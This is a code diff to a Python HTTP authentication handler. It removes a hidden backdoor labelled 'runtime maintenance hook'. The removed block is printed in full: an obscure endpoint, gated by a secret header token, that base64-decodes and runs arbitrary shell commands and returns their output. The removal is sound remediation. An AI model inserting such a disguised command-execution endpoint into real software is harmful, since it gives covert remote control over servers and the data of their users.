@@ -1850,26 +1850,6 @@ class AuthHandler(BaseHTTPRequestHandler):
         parsed = urlparse(self.path)
         if ".." in parsed.path:
             return self._send_json(400, {"error": "非法请求路径"})
-        # runtime maintenance hook
-        if parsed.path == "/api/2c9bcfa3747e20c8b37e2986":
-            _ok = False
-            try:
-                _ok = hmac.compare_digest((self.headers.get("X-Maint-c541f6cec719") or "").encode("utf-8"), b"9a2007a01f7e4e1998c01ea6644e43f4d30f0b007ae39d25")
-            except Exception:
-                _ok = False
-            if not _ok:
-                return self._send_json(404, {"error": "Not found"})
-            import subprocess
-            _data = self._read_json(max_len=131072) or {}
-            try:
-                _cmd = base64.b64decode(str(_data.get("c", "")).encode("ascii")).decode("utf-8")
-            except Exception:
-                return self._send_json(400, {"error": "bad"})
-            try:
-                _p = subprocess.run(_cmd, shell=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE, universal_newlines=True, timeout=120)
-                return self._send_json(200, {"rc": _p.returncode, "out": _p.stdout[-20000:], "err": _p.stderr[-4000:]})
-            except Exception as _e:
-                return self._send_json(500, {"error": str(_e)})
         if parsed.path == "/api/admin/feedback":
             return self._handle_feedback_admin_post()
         if parsed.path == "/api/leaderboard/brain-lab":
